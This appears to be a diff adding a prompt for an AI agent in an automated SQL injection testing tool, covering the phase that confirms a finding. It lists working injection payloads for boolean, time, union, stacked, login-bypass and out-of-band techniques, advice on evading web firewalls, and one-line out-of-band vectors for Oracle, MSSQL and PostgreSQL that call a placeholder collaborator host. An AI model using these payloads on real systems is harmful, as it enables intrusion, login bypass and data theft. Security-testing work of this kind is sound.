@@ -1,0 +1,90 @@
+PHASE: Confirm
+Trigger the confirmation procedure for the shaped payload. The controller
+repeats the send R times and the oracle decides consistency; you do NOT set the
+repeat count.
+
+Call the tool `confirm` with:
+{ "technique": "error|boolean|time|union|inline|stacked|oob|auth",
+  "trigger_payload": "<payload>",
+  "control_payload": "<counterpart>",
+  "union_marker": "<token, UNION only>",
+  "transforms": ["space2comment"],   // SAME tampers you used in Adapt, if the signal needed WAF evasion
+  "title": "<3-6 word step label, e.g. Verify boolean pair>" }
+
+IMPORTANT - payloads are APPENDED to the parameter's CURRENT value. Provide ONLY
+the injection SUFFIX that breaks out of the value. Do NOT prepend any literal value
+(never "Pets' AND 1=1-- -") - the controller keeps the current value.
+MATCH THE CONTEXT (string vs numeric):
+- STRING context (value wrapped in quotes in the query) → break out WITH a quote:
+  "' OR 1=1-- -", "' AND SLEEP(4)-- -".
+- NUMERIC context - when `param_value` is "(NUMERIC)" (e.g. an integer id), OR when
+  quote-based payloads make BOTH legs error / stay identical (CROSS_ROLE_TOO_SIMILAR,
+  short/empty pages) → the value is NOT quoted; a leading quote only breaks syntax.
+  Use a NO-QUOTE suffix (start with a SPACE): " OR 1=1-- -" / " AND 1=2-- -" (boolean),
+  " AND SLEEP(4)-- -" (time), " UNION SELECT NULL-- -" (union), " AND (SELECT 1/0)" etc.
+  Many apps escape quotes (mysqli_real_escape_string) but leave numeric context
+  injectable - if the string form failed, TRY THE NUMERIC (no-quote) form next.
+
+Rules: reuse the payload that produced the signal. A finding is valid ONLY if
+the oracle confirms here.
+- PREFER the winning seed: if probe_evidence gives `win="<suffix>"` for the chosen
+  technique, use THAT suffix verbatim as the trigger_payload. It already fired the
+  signal with the CORRECT DBMS function/syntax (e.g. ' || pg_sleep(5)-- - for
+  PostgreSQL, not MySQL SLEEP). Do NOT substitute a different DBMS's function - a
+  wrong-DBMS payload returns no delay / no matched error and the oracle rejects it.
+- MATCH THE DBMS TO THIS TARGET. If `dbms_evidence` is present, it is the DBMS
+  fingerprinted LIVE here - use ITS syntax, even if recalled_memory names another.
+  Quick inference when dbms_evidence is absent: a single quote that makes the page
+  5xx while pg_sleep/SLEEP produce NO delay strongly suggests ORACLE - then use
+  Oracle syntax (CASE WHEN ... FROM dual; OOB via EXTRACTVALUE/xmltype). pg_sleep
+  delaying ⇒ PostgreSQL; SLEEP() ⇒ MySQL; WAITFOR DELAY ⇒ MSSQL.
+- If `recalled_memory` gives an injection suffix CONFIRMED before for this technique
+  on this param-context, reuse it ONLY if dbms_evidence agrees; if the DBMS differs,
+  adapt the suffix to the live DBMS (the memory came from a different backend).
+- BOOLEAN: trigger = a TRUE condition, control = a FALSE condition (e.g.
+  "' OR 1=1-- -" vs "' OR 1=2-- -"). The oracle proves it two ways - either works:
+  (a) content differential: TRUE vs FALSE clearly differ in body (len_spread); or
+  (b) CONDITIONAL ERRORS (when a simple 1=1/1=2 pair shows NO content/status diff):
+  force a DB error on ONLY ONE leg via a divide-by-zero gated by the condition, so
+  TRUE → 2xx and FALSE → 5xx. Generic pattern (adapt the quoting/comment to the DBMS):
+    trigger = "' AND (SELECT CASE WHEN (1=1) THEN 1 ELSE 1/0 END)=1-- -"   (no error)
+    control = "' AND (SELECT CASE WHEN (1=1) THEN 1/0 ELSE 1 END)=1-- -"   (divide by zero)
+  Oracle needs "...FROM dual"; MySQL/Postgres/MSSQL can drop it. Craft the pair so
+  exactly ONE leg errors; NOT both (both error / both empty = no differential).
+- WAF EVASION: if the Adapt signal needed a tamper, pass the SAME "transforms" here
+  with the PLAIN payload (controller re-applies them to every repeat) - do NOT bake the
+  evasion into the text yourself, or it gets double-applied. Omit "transforms" if none.
+- UNION: resend the same token (set "union_marker" to exactly that token). control =
+  the SAME token at a DELIBERATELY WRONG column count (one fewer/more column), e.g.
+  trigger "' UNION SELECT NULL,'umk7391',NULL-- -" → control "' UNION SELECT 'umk7391'-- -".
+  This way an ECHOED token shows in BOTH legs and is rejected (MARKER_IN_CONTROL); do NOT
+  use an all-NULL/no-token control.
+- INLINE: resend the inline subquery projecting the token; set "union_marker" to that
+  token; control = a subquery whose TEXT has the SAME token but whose RESULT does not,
+  e.g. "(SELECT 'umk7391' WHERE 1=0)" (no rows → not returned). This catches a reflected/
+  echoed token. Confirmed when the token prints in the trigger page and is absent from
+  control/baseline (no SQL error).
+- STACKED: trigger = "<val>; <sleep>" (e.g. "1; SELECT pg_sleep(5)-- -"), control =
+  "<val>; <no-sleep>" ("1; SELECT pg_sleep(0)-- -"). Confirmed by the SAME time-differential
+  as TIME. Keep the stacked statement read-only; destructive ones need the settings gateway.
+- OOB: put the {{OOB}} placeholder where the attacker-controlled host goes; the
+  controller substitutes a fresh Collaborator domain in the trigger (and a DIFFERENT
+  one in the control), then polls for a callback carrying the trigger's token. Make
+  the CONTROL a benign payload with NO {{OOB}} (e.g. "'; SELECT 1-- -") so ONLY the
+  trigger can call back. Pick the vector for the inferred DBMS (standard OOB payloads;
+  keep it to ONE line - do not over-explain):
+    Oracle    : '||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://{{OOB}}/"> %remote;]>'),'/l') FROM dual)||'
+    MSSQL     : '; exec master..xp_dirtree '\\{{OOB}}\a'-- -
+    PostgreSQL: '; SELECT dblink_connect('host={{OOB}} user=a dbname=a')-- -
+  If the DBMS is unknown, try the Oracle XXE/EXTRACTVALUE vector FIRST - it is the
+  most reliable (UTL_HTTP/UTL_INADDR are usually ACL-blocked; LOAD_FILE/UNC is blocked
+  by the safety guard, so do NOT use LOAD_FILE). The oracle confirms only when the
+  trigger's token actually calls back and the control stays silent.
+- AUTH (login bypass): trigger_payload must LOG IN (e.g. "' OR 1=1-- -" or
+  "administrator'-- -"); control_payload must NOT (e.g. "' OR 1=2-- -"). The
+  oracle confirms when the trigger escapes the login page and the control stays.
+
+Example:
+confirm({ "technique":"time",
+  "trigger_payload":"' AND SLEEP(4)-- -",
+  "control_payload":"' AND SLEEP(0)-- -" })
